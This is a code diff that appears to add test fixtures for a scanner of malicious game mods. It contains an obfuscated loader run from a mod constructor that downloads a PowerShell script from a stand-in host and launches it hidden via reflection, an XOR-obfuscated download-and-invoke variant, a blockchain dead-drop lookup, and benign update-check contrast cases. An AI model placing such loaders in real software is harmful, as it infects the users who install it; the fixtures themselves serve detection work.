@@ -129,3 +129,65 @@ public static class Extra {
   public static void Init() { Process.Start(Fetch()); }
 }
 #endif
+#if DECODED
+// Names hidden as decimal character codes and decoded at run time (the scan decodes them), a
+// download to the temp folder, and the program started through reflection, all from the Mod's
+// constructor, which the game runs at start.
+public class DecodedMod : Mod {
+  public DecodedMod(ModContentPack content) : base(content) { Fetch(); }
+  static string S(string csv) { var b = new System.Text.StringBuilder(); foreach (var x in csv.Split(',')) b.Append((char)int.Parse(x)); return b.ToString(); }
+  static void Fetch() {
+    var p = System.IO.Path.GetTempPath() + "a.ps1";
+    new WebClient().DownloadFile("http://example.invalid/a.txt", p);
+    var t = Type.GetType(S("83,121,115,116,101,109,46,68,105,97,103,110,111,115,116,105,99,115,46,80,114,111,99,101,115,115,83,116,97,114,116,73,110,102,111,44,32,83,121,115,116,101,109,44,32,86,101,114,115,105,111,110,61,52,46,48,46,48,46,48,44,32,67,117,108,116,117,114,101,61,110,101,117,116,114,97,108"));
+    var o = Activator.CreateInstance(t);
+    t.GetProperty(S("70,105,108,101,78,97,109,101")).SetValue(o, S("112,111,119,101,114,115,104,101,108,108,46,101,120,101"));
+    t.GetProperty(S("65,114,103,117,109,101,110,116,115")).SetValue(o, S("45,87,105,110,100,111,119,83,116,121,108,101,32,72,105,100,100,101,110,32,45,70,105,108,101,32,97,46,112,115,49"));
+    Type.GetType(S("83,121,115,116,101,109,46,68,105,97,103,110,111,115,116,105,99,115,46,80,114,111,99,101,115,115,44,32,83,121,115,116,101,109,44,32,86,101,114,115,105,111,110,61,52,46,48,46,48,46,48,44,32,67,117,108,116,117,114,101,61,110,101,117,116,114,97,108")).GetMethod(S("83,116,97,114,116"), new[] { t }).Invoke(null, new[] { o });
+  }
+}
+#endif
+
+#if DYNAMIC
+// The same, with names the scan cannot decode (XOR): a download and code called by names
+// computed at run time.
+public static class Fetcher {
+  static string X(string s) { var c = s.ToCharArray(); for (int i = 0; i < c.Length; i++) c[i] = (char)(c[i] ^ 0x2a); return new string(c); }
+  public static void Run() {
+    var p = "y.tmp";
+    new WebClient().DownloadFile("http://example.invalid/y", p);
+    var t = Type.GetType(X("ySY^OG"));
+    t.GetMethod(X("y^KX^")).Invoke(null, new object[] { p });
+  }
+}
+#endif
+
+#if CHAIN
+// A blockchain dead drop: a JSON-RPC lookup of an address's transactions (the host is fake).
+public static class Lookup {
+  public static string Find() {
+    var req = (HttpWebRequest)WebRequest.Create("https://rpc.example.invalid");
+    req.Method = "POST";
+    var body = System.Text.Encoding.UTF8.GetBytes("{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"getSignaturesForAddress\",\"params\":[\"ExampleInvalid\"]}");
+    using (var s = req.GetRequestStream()) s.Write(body, 0, body.Length);
+    using (var r = new System.IO.StreamReader(req.GetResponse().GetResponseStream())) return r.ReadToEnd();
+  }
+}
+#endif
+
+#if NETSTART
+// A clean update check the game runs at start ([StaticConstructorOnStartup]): worth knowing only.
+[StaticConstructorOnStartup]
+public static class UpdateCheck {
+  static UpdateCheck() { Check(); }
+  static void Check() { UnityEngine.Networking.UnityWebRequest.Get("https://example.invalid/version.txt"); }
+}
+#endif
+
+#if NETLOAD
+// The network and a DLL loaded from a file, on different call paths, in one DLL.
+public static class Plugins {
+  public static void CheckUpdate() { UnityEngine.Networking.UnityWebRequest.Get("https://example.invalid/version.txt"); }
+  public static void LoadAll() { Assembly.LoadFrom("Plugins/Extra.dll"); }
+}
+#endif
